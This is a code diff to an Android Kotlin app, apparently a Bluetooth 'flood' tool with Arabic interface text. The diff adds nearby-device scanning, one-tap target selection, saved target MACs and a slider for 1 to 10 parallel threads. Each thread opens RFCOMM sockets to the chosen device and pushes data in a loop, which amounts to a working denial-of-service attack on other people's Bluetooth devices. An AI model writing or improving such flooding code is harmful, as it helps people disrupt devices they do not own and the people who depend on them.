@@ -8,16 +8,15 @@ import android.content.BroadcastReceiver
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
+import android.content.SharedPreferences
 import android.os.Build
 import android.os.Bundle
-import android.widget.Button
-import android.widget.EditText
-import android.widget.LinearLayout
-import android.widget.TextView
+import android.widget.*
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
 import java.io.OutputStream
-import java.util.UUID
+import java.text.SimpleDateFormat
+import java.util.*
 import kotlin.concurrent.thread
 
 class MainActivity : AppCompatActivity() {
@@ -28,10 +27,17 @@ class MainActivity : AppCompatActivity() {
     private lateinit var startBtn: Button
     private lateinit var stopBtn: Button
     private lateinit var scanBtn: Button
+    private lateinit var stopScanBtn: Button
     private lateinit var devicesList: LinearLayout
+    private lateinit var scanProgress: ProgressBar
+    private lateinit var threadSeekBar: SeekBar
+    private lateinit var threadCountText: TextView
 
     private val adapter: BluetoothAdapter? = BluetoothAdapter.getDefaultAdapter()
     private var isFlooding = false
+    private var isScanning = false
+    private val foundDevices = mutableMapOf<String, String>() // MAC -> Name
+    private lateinit var prefs: SharedPreferences
 
     private val UUIDs = listOf(
         UUID.fromString("00001101-0000-1000-8000-00805F9B34FB"), // SPP
@@ -47,9 +53,12 @@ class MainActivity : AppCompatActivity() {
                 val device: BluetoothDevice? =
                     intent.getParcelableExtra(BluetoothDevice.EXTRA_DEVICE)
                 device?.let {
-                    val name = try { it.name ?: "بدون اسم" } catch (e: SecurityException) { "بدون اسم" }
                     val mac = it.address
-                    addDeviceButton(name, mac)
+                    val name = try { it.name ?: "بدون اسم" } catch (e: SecurityException) { "بدون اسم" }
+                    if (!foundDevices.containsKey(mac)) {
+                        foundDevices[mac] = name
+                        addDeviceButton(name, mac)
+                    }
                 }
             }
         }
@@ -65,11 +74,38 @@ class MainActivity : AppCompatActivity() {
         startBtn = findViewById(R.id.startBtn)
         stopBtn = findViewById(R.id.stopBtn)
         scanBtn = findViewById(R.id.scanBtn)
+        stopScanBtn = findViewById(R.id.stopScanBtn)
         devicesList = findViewById(R.id.devicesList)
+        scanProgress = findViewById(R.id.scanProgress)
+        threadSeekBar = findViewById(R.id.threadSeekBar)
+        threadCountText = findViewById(R.id.threadCountText)
+
+        prefs = getSharedPreferences("BTFloodPrefs", MODE_PRIVATE)
+        macInput.setText(prefs.getString("last_mac", ""))
 
         requestPermissions()
 
+        // حفظ الـ MAC تلقائياً عند التغيير
+        macInput.setOnFocusChangeListener { _, _ ->
+            prefs.edit().putString("last_mac", macInput.text.toString()).apply()
+        }
+
+        // شريط التمرير (1 إلى 10)
+        threadSeekBar.setOnSeekBarChangeListener(object : SeekBar.OnSeekBarChangeListener {
+            override fun onProgressChanged(seekBar: SeekBar?, progress: Int, fromUser: Boolean) {
+                val count = progress + 1
+                threadCountText.text = count.toString()
+                prefs.edit().putInt("threads", count).apply()
+            }
+            override fun onStartTrackingTouch(seekBar: SeekBar?) {}
+            override fun onStopTrackingTouch(seekBar: SeekBar?) {}
+        })
+        val savedThreads = prefs.getInt("threads", 5)
+        threadSeekBar.progress = savedThreads - 1
+        threadCountText.text = savedThreads.toString()
+
         scanBtn.setOnClickListener { startScan() }
+        stopScanBtn.setOnClickListener { stopScan() }
 
         startBtn.setOnClickListener {
             val mac = macInput.text.toString().trim()
@@ -77,13 +113,14 @@ class MainActivity : AppCompatActivity() {
                 statusText.text = "الحالة: أدخل عنوان MAC أو اختار جهاز"
                 return@setOnClickListener
             }
+            prefs.edit().putString("last_mac", mac).apply()
             startFlood(mac)
         }
 
         stopBtn.setOnClickListener {
             isFlooding = false
             statusText.text = "الحالة: تم إيقاف الإغراق"
-            logText.text = "السجل: تم الإيقاف"
+            appendLog("تم إيقاف الإغراق يدوياً")
         }
     }
 
@@ -99,28 +136,71 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
+    private fun appendLog(msg: String) {
+        val time = SimpleDateFormat("HH:mm:ss", Locale.getDefault()).format(Date())
+        runOnUiThread {
+            logText.append("\n[$time] $msg")
+        }
+    }
+
     private fun startScan() {
         if (adapter == null) {
             statusText.text = "الحالة: البلوتوث غير متاح"
             return
         }
+        if (isScanning) return
         if (adapter.isDiscovering) adapter.cancelDiscovery()
+        foundDevices.clear()
         devicesList.removeAllViews()
+        isScanning = true
+        scanProgress.visibility = android.view.View.VISIBLE
+        scanProgress.progress = 0
+        stopScanBtn.isEnabled = true
         statusText.text = "الحالة: جاري البحث..."
 
         registerReceiver(receiver, IntentFilter(BluetoothDevice.ACTION_FOUND))
         adapter.startDiscovery()
+
+        // محاكاة شريط التقدم والانتهاء بعد 12 ثانية
+        thread {
+            for (i in 1..100) {
+                if (!isScanning) break
+                Thread.sleep(120)
+                runOnUiThread { scanProgress.progress = i }
+            }
+            runOnUiThread {
+                if (isScanning) {
+                    stopScan()
+                }
+            }
+        }
+    }
+
+    private fun stopScan() {
+        if (!isScanning) return
+        isScanning = false
+        try { unregisterReceiver(receiver) } catch (e: Exception) {}
+        adapter?.cancelDiscovery()
+        scanProgress.visibility = android.view.View.GONE
+        stopScanBtn.isEnabled = false
+        statusText.text = "الحالة: تم إيقاف البحث (${foundDevices.size} جهاز)"
+        appendLog("انتهى البحث، عدد الأجهزة: ${foundDevices.size}")
     }
 
     private fun addDeviceButton(name: String, mac: String) {
-        val btn = Button(this)
-        btn.text = "$name\n$mac"
-        btn.setOnClickListener {
-            macInput.setText(mac)
-            statusText.text = "الحالة: تم اختيار $name"
-            adapter?.cancelDiscovery()
+        runOnUiThread {
+            val btn = Button(this)
+            btn.text = "$name\n$mac"
+            btn.setBackgroundColor(0xFFE3F2FD.toInt())
+            btn.setTextColor(0xFF0D47A1.toInt())
+            btn.setOnClickListener {
+                macInput.setText(mac)
+                prefs.edit().putString("last_mac", mac).apply()
+                statusText.text = "الحالة: تم اختيار $name"
+                if (isScanning) stopScan()
+            }
+            devicesList.addView(btn)
         }
-        devicesList.addView(btn)
     }
 
     private fun startFlood(mac: String) {
@@ -140,12 +220,12 @@ class MainActivity : AppCompatActivity() {
         startBtn.isEnabled = false
         stopBtn.isEnabled = true
         statusText.text = "الحالة: جاري الإغراق..."
-        logText.text = "السجل: بدء الإغراق على $mac"
+        appendLog("بدء الإغراق على $mac")
 
         adapter?.cancelDiscovery()
+        val threadCount = threadSeekBar.progress + 1
 
-        // 5 Threads متوازية، كل واحد يجرب UUID مختلف
-        for (i in 0 until 5) {
+        for (i in 0 until threadCount) {
             val uuid = UUIDs[i % UUIDs.size]
             thread {
                 try {
@@ -169,9 +249,7 @@ class MainActivity : AppCompatActivity() {
                             output.flush()
                             count++
                             if (count % 50 == 0) {
-                                runOnUiThread {
-                                    logText.text = "السجل: Thread $i أرسل $count دفعة"
-                                }
+                                appendLog("Thread $i (UUID:${uuid.toString().take(8)}) أرسل $count دفعة")
                             }
                         } catch (e: Exception) {
                             break
@@ -179,9 +257,7 @@ class MainActivity : AppCompatActivity() {
                     }
                     socket.close()
                 } catch (e: Exception) {
-                    runOnUiThread {
-                        logText.text = "السجل: Thread $i فشل - ${e.message}"
-                    }
+                    appendLog("Thread $i فشل: ${e.message}")
                 }
             }
         }
@@ -190,6 +266,7 @@ class MainActivity : AppCompatActivity() {
     override fun onDestroy() {
         super.onDestroy()
         isFlooding = false
+        isScanning = false
         try { unregisterReceiver(receiver) } catch (e: Exception) {}
         adapter?.cancelDiscovery()
     }
